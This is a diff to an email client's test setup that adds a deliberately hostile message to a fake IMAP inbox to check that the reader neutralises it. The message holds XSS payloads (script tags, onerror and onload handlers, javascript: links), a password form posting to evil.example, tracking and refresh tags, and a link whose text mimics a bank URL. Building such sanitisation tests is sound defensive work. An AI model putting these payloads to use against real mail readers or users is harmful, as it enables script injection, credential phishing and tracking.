@@ -88,7 +88,43 @@ const inbox = () => [
   },
 ]
 
-const imap = await startImap({ inbox: inbox() })
+/** Mail written to attack the reader: none of it may run, load or show as markup. */
+const hostile = () => [
+  {
+    raw: raw({
+      id: "xss-1@evil.example",
+      from: '"<svg onload=parent.__xss=1>" <mallory@evil.example>',
+      subject: "<img src=x onerror=parent.__xss=1> Invoice overdue",
+      date: hoursAgo(48),
+      html: [
+        "<script>parent.__xss = 1</script>",
+        '<img src="x" onerror="parent.__xss = 1">',
+        "<svg><script>parent.__xss = 1</script></svg>",
+        '<a id="js" href="javascript:parent.__xss = 1">Pay now</a>',
+        '<iframe src="javascript:parent.__xss = 1"></iframe>',
+        '<object data="https://evil.example/x.swf"></object>',
+        '<form action="https://evil.example/steal"><input name="password"></form>',
+        '<meta http-equiv="refresh" content="0;url=https://evil.example">',
+        '<base href="https://evil.example/">',
+        "<style>@import url(https://evil.example/x.css); body { background: url(javascript:parent.__xss=1) }</style>",
+        '<div style="background-image:url(https://evil.example/track.gif)">Your invoice is overdue.</div>',
+        '<a href="https://evil.example/login">https://bank.example/login</a>',
+      ].join(""),
+      text: "Your invoice is overdue.",
+    }),
+    flags: ["\\Seen"],
+  },
+]
+
+/**
+ * Hoodiecrow keeps a message as a binary string: UTF-8 text (names like "Lucía") goes in as its
+ * bytes, as it arrives over the wire.
+ */
+const wire = (message: string) => Buffer.from(message, "utf8").toString("binary")
+
+const imap = await startImap({
+  inbox: [...inbox(), ...hostile()].map((message) => ({ ...message, raw: wire(message.raw) })),
+})
 const smtp = await startSmtp(true)
 const control = Bun.serve({
   port: 0,
